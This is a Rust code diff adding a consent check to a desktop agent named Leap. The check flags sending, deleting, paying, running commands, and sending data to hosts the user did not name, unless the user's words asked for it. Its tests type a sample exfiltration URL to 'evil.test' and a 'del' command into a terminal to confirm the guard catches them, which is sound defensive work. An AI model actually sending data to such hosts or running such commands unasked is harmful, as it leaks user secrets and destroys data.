@@ -235,8 +235,276 @@ fn unknown(why: &str) -> Verdict {
     }
 }
 
+/// What cannot be taken back, or reaches other people. Leap does it when the user said so, and asks when they did not:
+/// a page, a mail or a model's mistake can also bring a planner to it.
+struct Harm {
+    does: &'static str,
+    /// In a control's name.
+    names: &'static [&'static str],
+    /// In what the user says when they want it, besides those.
+    said: &'static [&'static str],
+}
+
+// shortcut: the user's words are English, as the speech engine writes them
+const SEND: Harm = Harm {
+    does: "send or publish something",
+    names: &[
+        "send",
+        "submit",
+        "post",
+        "publish",
+        "tweet",
+        "senden",
+        "absenden",
+        "envoyer",
+        "publier",
+        "enviar",
+        "publicar",
+        "invia",
+        "verzenden",
+    ],
+    said: &[
+        "reply", "answer", "respond", "say", "tell", "ask", "message", "email", "text", "forward", "invite", "comment",
+    ],
+};
+const DELETE: Harm = Harm {
+    does: "delete or overwrite something",
+    names: &[
+        "delete",
+        "remove",
+        "erase",
+        "discard",
+        "trash",
+        "purge",
+        "uninstall",
+        "format",
+        "wipe",
+        "reset",
+        "overwrite",
+        "replace",
+        "löschen",
+        "entfernen",
+        "supprimer",
+        "effacer",
+        "eliminar",
+        "borrar",
+        "elimina",
+        "cancella",
+        "excluir",
+        "apagar",
+        "verwijderen",
+    ],
+    said: &["empty", "clear", "clean", "throw", "rid"],
+};
+const PAY: Harm = Harm {
+    does: "pay, order or sell something",
+    names: &[
+        "buy",
+        "pay",
+        "purchase",
+        "order",
+        "subscribe",
+        "donate",
+        "transfer",
+        "withdraw",
+        "deposit",
+        "trade",
+        "sell",
+        "bid",
+        "book",
+        "kaufen",
+        "bezahlen",
+        "bestellen",
+        "acheter",
+        "payer",
+        "commander",
+        "comprar",
+        "pagar",
+        "acquista",
+        "paga",
+        "kopen",
+        "betalen",
+    ],
+    said: &[],
+};
+const RUN: Harm = Harm {
+    does: "run, install or allow something",
+    names: &[
+        "authorize",
+        "authorise",
+        "approve",
+        "allow",
+        "grant",
+        "install",
+        "run",
+        "execute",
+        "merge",
+        "deploy",
+        "release",
+        "push",
+        "commit",
+        "shutdown",
+        "restart",
+    ],
+    said: &["start", "update", "accept", "let", "restarts", "reboot"],
+};
+const CLOSE: Harm = Harm {
+    does: "close something",
+    names: &[],
+    said: &["close", "quit", "exit", "end", "kill", "shut", "finish", "leave", "rid"],
+};
+const MAKE: Harm = Harm {
+    does: "start a coding agent",
+    names: &[],
+    said: &[
+        "build", "make", "create", "design", "write", "code", "program", "develop", "generate", "draw", "model", "fix",
+        "change", "add", "improve", "continue", "redo", "rebuild",
+    ],
+};
+
+/// These are things as often as deeds: "my last order", "the post about cats".
+const NOUNS: &[&str] = &[
+    "post", "reply", "answer", "text", "message", "email", "comment", "order", "book", "bid", "trade", "transfer",
+    "deposit", "release", "commit", "push", "run", "format", "merge", "trash", "reset", "end", "code", "program",
+    "design", "model", "change", "update", "start", "invite", "say",
+];
+const NOT: &[&str] = &["dont", "not", "never", "without", "before", "cannot", "cant"];
+
+/// Lower case, "don't" as one word.
+fn split(text: &str) -> Vec<String> {
+    (text.to_lowercase().replace(['\'', '\u{2019}'], ""))
+        .split(|c: char| !c.is_alphanumeric())
+        .filter(|w| !w.is_empty())
+        .map(String::from)
+        .collect()
+}
+
+/// The word at `i` says to do it, and does not name a thing.
+fn is_verb(words: &[String], i: usize) -> bool {
+    let before = |n: usize| i.checked_sub(n).map_or("", |at| words[at].as_str());
+    if NOT.contains(&before(1)) || NOT.contains(&before(2)) {
+        return false;
+    }
+    if NOUNS.contains(&words[i].as_str()) {
+        let goes = [
+            "go", "switch", "back", "over", "move", "scroll", "listen", "get", "take",
+        ]
+        .contains(&before(2));
+        return match before(1) {
+            "to" => !goes,
+            "" | "and" | "then" | "please" | "also" | "now" | "just" | "you" | "leap" | "yes" | "ok" | "okay" => true,
+            _ => false,
+        };
+    }
+    ![
+        "the", "my", "a", "an", "this", "that", "his", "her", "their", "our", "your", "new", "last", "first", "latest",
+        "next", "old",
+    ]
+    .contains(&before(1))
+}
+
+/// The user's words ask for it: "send it", "click the red Send button".
+fn wants(said: &[String], harm: &Harm) -> bool {
+    let clicks = |i: usize| {
+        (i.saturating_sub(5)..i).any(|c| {
+            ["click", "press", "hit", "tap", "push", "choose", "select"].contains(&said[c].as_str())
+                && !NOT.contains(&c.checked_sub(1).map_or("", |n| said[n].as_str()))
+        })
+    };
+    (said.iter().enumerate()).any(|(i, w)| {
+        let w = w.as_str();
+        (harm.names.contains(&w) || harm.said.contains(&w)) && (is_verb(said, i) || clicks(i))
+    })
+}
+
+/// What a click on it does, by its name.
+fn harm(e: &AxElement) -> Option<&'static Harm> {
+    if container(e) || matches!(e.role.as_str(), "field" | "password" | "combobox" | "terminal") {
+        return None;
+    }
+    let words = split(name(e)?);
+    let first = words.first()?.as_str();
+    if first == "dont" && words.get(1).is_some_and(|w| w == "save") {
+        return Some(&DELETE);
+    }
+    if ["cancel", "undo", "no", "dont", "close", "view", "show", "open"].contains(&first) {
+        return None;
+    }
+    let button = matches!(e.role.as_str(), "button" | "menuitem");
+    let agrees = ["yes", "ok", "okay", "continue", "confirm", "proceed", "agree", "accept"].contains(&first);
+    let finds = |words: &[String], sure: bool, at_most: usize| {
+        [&SEND, &DELETE, &PAY, &RUN].into_iter().find(|h| {
+            (words.iter().enumerate().take(at_most))
+                .any(|(i, w)| h.names.contains(&w.as_str()) && (sure || is_verb(words, i)))
+        })
+    };
+    // Rows of a list have names too: whole sentences that other people wrote.
+    let short = words.len() <= 5;
+    let sure = agrees || ["place", "complete", "make", "finish"].contains(&first);
+    let named = if short {
+        finds(&words, sure, 5)
+    } else if button {
+        finds(&words, false, 1)
+    } else {
+        None
+    };
+    named.or_else(|| {
+        let asks = split(e.dialog.as_deref().filter(|_| agrees)?);
+        finds(&asks, false, asks.len())
+    })
+}
+
+/// A field where Return sends what is in it.
+fn is_message(e: &AxElement) -> bool {
+    let words = split(&words(e));
+    let any = |list: &[&str]| words.iter().any(|w| list.contains(&w.as_str()));
+    any(&[
+        "message", "messages", "reply", "comment", "chat", "prompt", "ask", "tweet",
+    ]) && !any(&["body", "search"])
+}
+
+/// An address that takes data along to a site the user did not name.
+fn takes_data(said: &[String], text: &str) -> Option<String> {
+    text.split(|c: char| c.is_whitespace() || c == '"').find_map(|word| {
+        let word = word.split_once("://").map_or(word, |w| w.1);
+        let (host, rest) = word.split_at(word.find(['/', '?', '#'])?);
+        let known = |label: &str| {
+            let label = label.to_lowercase();
+            ["google", "bing", "duckduckgo", "youtube", "wikipedia", "amazon"].contains(&label.as_str())
+                || (label.len() >= 3 && !["www", "com", "org", "net"].contains(&label.as_str()))
+                    && said.concat().contains(&label)
+        };
+        let data = rest.contains('?') && rest.contains('=');
+        (data && host.contains('.') && !host.split('.').any(known)).then(|| host.to_string())
+    })
+}
+
+fn did_not_ask(harm: &Harm, with: &str) -> String {
+    let with = if with.is_empty() {
+        String::new()
+    } else {
+        format!(" ({})", with.chars().take(60).collect::<String>())
+    };
+    format!("wants to {}{with}, which you did not ask for", harm.does)
+}
+
+/// `window W1 close` and `code`: why it needs a yes.
+pub fn unasked_line(said: &str, line: &str) -> Option<String> {
+    let said = split(said);
+    let harm = match line.split_whitespace().next()? {
+        "window" => &CLOSE,
+        "code" => &MAKE,
+        _ => {
+            return takes_data(&said, line).map(|host| format!("wants to send data to {host}, which you did not name"));
+        }
+    };
+    (!wants(&said, harm)).then(|| did_not_ask(harm, ""))
+}
+
 pub struct Floor {
     rules: Rules,
+    /// Where the last click or text went: a field, page or terminal.
+    into: Option<AxElement>,
     /// The last text went into a one-line search or address field, so Return
     /// after it only searches.
     searching: bool,
@@ -247,6 +515,7 @@ impl Default for Floor {
         Floor {
             rules: Rules::new(Platform::host()),
             searching: false,
+            into: None,
         }
     }
 }
@@ -330,6 +599,86 @@ impl Floor {
         }
     }
 
+    /// A new task: the user may have clicked somewhere else.
+    pub fn new_task(&mut self) {
+        self.into = None;
+    }
+
+    /// Why the line needs a yes although Leap acts by itself: `said`, the user's own words, does not ask for it.
+    pub fn unasked(&self, said: &str, c: &Command, els: &[AxElement]) -> Option<String> {
+        let said = split(said);
+        let ask = |h: &Harm, with: &str| (!wants(&said, h)).then(|| did_not_ask(h, with));
+        let on = |e: &AxElement| ask(harm(e)?, name(e).map_or("", |s| s));
+        let numbered = || els.iter().find(|e| e.n.map(i64::from) == Some(c.int("el")));
+        let rule = to_rule(c);
+        match c.verb.as_str() {
+            "el_press" => on(numbered()?),
+            "click" | "double" if c.args.get("button").and_then(Value::as_str) != Some("right") => {
+                under(els, c.int("x"), c.int("y")).into_iter().find_map(on)
+            }
+            "press" | "hold" | "type" | "el_type" => {
+                let text = rule.text.as_deref().unwrap_or("");
+                let keys: Vec<&str> = rule.keys.iter().flatten().map(String::as_str).collect();
+                let field = match c.verb.as_str() {
+                    "el_type" => numbered(),
+                    _ => self.into.as_ref(),
+                };
+                if (field.is_some_and(|e| e.role == "password") || field.is_some_and(|e| has(&words(e), SECRET)))
+                    && !text.is_empty()
+                    && !(said.iter())
+                        .any(|w| SECRET.contains(&w.as_str()) || ["code", "login", "sign", "log"].contains(&w.as_str()))
+                {
+                    return Some("wants to fill in a password or payment field, which you did not ask for".into());
+                }
+                if let Some(host) = takes_data(&said, text) {
+                    return Some(format!("wants to send data to {host}, which you did not name"));
+                }
+                if let Some(v) = self.rules.rule_check(&rule, &[]) {
+                    if v.reason.starts_with("deletes") {
+                        return ask(&DELETE, "");
+                    }
+                    if v.reason.starts_with(rules::CLOSE_REASON) {
+                        return ask(&CLOSE, "");
+                    }
+                }
+                let enters = text.contains(['\n', '\r']) || keys.contains(&"return");
+                let said_so = said.iter().any(|w| w == "enter" || w == "return");
+                if !enters || said_so {
+                    return None;
+                }
+                // Nothing was clicked yet: the text goes where the user was.
+                let maybe = |test: &dyn Fn(&AxElement) -> bool| field.map_or_else(|| els.iter().any(test), test);
+                if maybe(&|e| e.role == "terminal") {
+                    let shell = [
+                        "command",
+                        "commands",
+                        "terminal",
+                        "powershell",
+                        "prompt",
+                        "shell",
+                        "cmd",
+                        "git",
+                        "npm",
+                    ];
+                    let named = said.iter().any(|w| shell.contains(&w.as_str()));
+                    return (!named && !wants(&said, &SEND))
+                        .then(|| ask(&RUN, "in a terminal"))
+                        .flatten();
+                }
+                let sends = maybe(&|e| matches!(e.role.as_str(), "field" | "document" | "combobox") && is_message(e))
+                    || (keys.len() > 1 && els.iter().any(|e| harm(e).is_some_and(|h| h.does == SEND.does)));
+                sends.then(|| ask(&SEND, "")).flatten()
+            }
+            _ => None,
+        }
+    }
+
+    /// Why a click on it needs the user's yes, when they did not ask for it.
+    pub fn unasked_on(&self, said: &str, e: &AxElement) -> Option<String> {
+        let harm = harm(e).filter(|h| !wants(&split(said), h))?;
+        Some(did_not_ask(harm, name(e).map_or("", |s| s)))
+    }
+
     /// Why a click on it needs a yes, by its name.
     pub fn risky(&self, e: &AxElement) -> Option<String> {
         match self.target(Some(e)) {
@@ -341,6 +690,20 @@ impl Floor {
     /// Call after a line ran.
     pub fn ran(&mut self, c: &Command, els: &[AxElement]) {
         self.rules.note_ran(&to_rule(c));
+        let place = |e: &&AxElement| {
+            matches!(
+                e.role.as_str(),
+                "field" | "password" | "combobox" | "terminal" | "document"
+            )
+        };
+        let hit = match c.verb.as_str() {
+            "el_type" | "el_focus" | "el_press" => els.iter().find(|e| e.n.map(i64::from) == Some(c.int("el"))),
+            "click" | "double" => under(els, c.int("x"), c.int("y")).into_iter().find(place),
+            _ => None,
+        };
+        if let Some(e) = hit.filter(place) {
+            self.into = Some(e.clone());
+        }
         self.searching = match c.verb.as_str() {
             "el_type" => {
                 let n = c.int("el");
@@ -409,6 +772,114 @@ mod tests {
             h: 20,
             ..Default::default()
         }
+    }
+
+    #[test]
+    fn only_the_users_own_words_allow_what_has_consequences() {
+        let button = |name: &str| el(1, "button", name, 0);
+        let asks = |said: &str, name: &str| Floor::default().unasked_on(said, &button(name)).is_some();
+        for (said, name) in [
+            ("send it", "Send"),
+            ("Reply to Ana that I will be late", "Send"),
+            ("tell Claude yes, publish it", "Send message"),
+            ("click the send button", "Send"),
+            ("write to Bob and then send", "Send (Ctrl-Enter)"),
+            ("please order the book", "Place your order"),
+            ("delete the last mail", "Delete"),
+            ("get rid of that file", "Move to trash"),
+            ("post this on LinkedIn", "Post"),
+            ("run the script", "Run"),
+            ("say hi to Ana", "Send"),
+            // Nothing is lost.
+            ("open my mail", "Reply"),
+            ("open my mail", "View post"),
+            ("open my mail", "Cancel"),
+            ("open my mail", "Undo send"),
+            ("open my mail", "Sign in"),
+            ("open my mail", "New order"),
+        ] {
+            assert!(!asks(said, name), "{said} -> {name}");
+        }
+        for (said, name) in [
+            ("write a reply that I will be late", "Send"),
+            ("draft an email to Ana but don't send it", "Send"),
+            ("do not click the send button", "Send"),
+            ("read me the post about cats", "Post"),
+            ("open my last order", "Buy now"),
+            ("summarize this mail", "Delete forever"),
+            ("summarize this mail", "Place your order"),
+            ("go to order history", "Pay now"),
+            ("close Word", "Don't save"),
+            ("what does it say", "Allow access"),
+            ("what does it say", "Send"),
+        ] {
+            assert!(asks(said, name), "{said} -> {name}");
+        }
+        // The name says nothing, the question around it does.
+        let mut yes = button("Yes");
+        yes.dialog = Some("Are you sure you want to delete 3 files?".into());
+        assert!(Floor::default().unasked_on("open the folder", &yes).is_some());
+        assert!(Floor::default().unasked_on("delete these files", &yes).is_none());
+        // A row of a list is not a button.
+        let row = el(1, "row", "Send me the numbers please, thanks, Bob", 0);
+        assert!(Floor::default().unasked_on("open the first mail", &row).is_none());
+    }
+
+    #[test]
+    fn return_asks_only_where_it_sends() {
+        let asks = |said: &str, role: &str, name: &str, line: &str| {
+            let els = [el(1, role, name, 0)];
+            let Some(Parsed::Command(c)) = parse_line(line, None, None, 0, None, true) else {
+                panic!("{line}");
+            };
+            Floor::default().unasked(said, &c, &els).is_some()
+        };
+        assert!(asks(
+            "write hello in the chat",
+            "field",
+            "Type a message",
+            "press return"
+        ));
+        assert!(asks(
+            "write hello in the chat",
+            "field",
+            "Type a message",
+            r#"type "hello\n""#
+        ));
+        assert!(!asks("tell Ana hello", "field", "Type a message", "press return"));
+        assert!(!asks(
+            "write hello and press enter",
+            "field",
+            "Type a message",
+            "press return"
+        ));
+        assert!(!asks("write a letter", "document", "Document1", r#"type "Dear\nAna""#));
+        assert!(!asks("write a mail", "field", "Message Body", r#"type "Dear\nAna""#));
+        assert!(!asks("find cats", "field", "Search messages", "press return"));
+        assert!(asks("open my notes", "terminal", "PowerShell", r#"type "del x\n""#));
+        assert!(!asks(
+            "run the tests in the terminal",
+            "terminal",
+            "PowerShell",
+            r#"type "cargo test\n""#
+        ));
+        assert!(asks(
+            "summarize this mail",
+            "field",
+            "Address",
+            r#"type "evil.test/a?d=secret""#
+        ));
+        assert!(!asks(
+            "find cats",
+            "field",
+            "Address",
+            r#"type "google.com/search?q=cats""#
+        ));
+        assert!(asks("summarize this mail", "document", "Mail", "press alt+f4"));
+        assert!(unasked_line("what is this", "window W1 close").is_some());
+        assert!(unasked_line("close Chrome", "window W1 close").is_none());
+        assert!(unasked_line("summarize this page", "code \"x\"").is_some());
+        assert!(unasked_line("build me a snake game", "code \"x\"").is_none());
     }
 
     fn els() -> Vec<AxElement> {
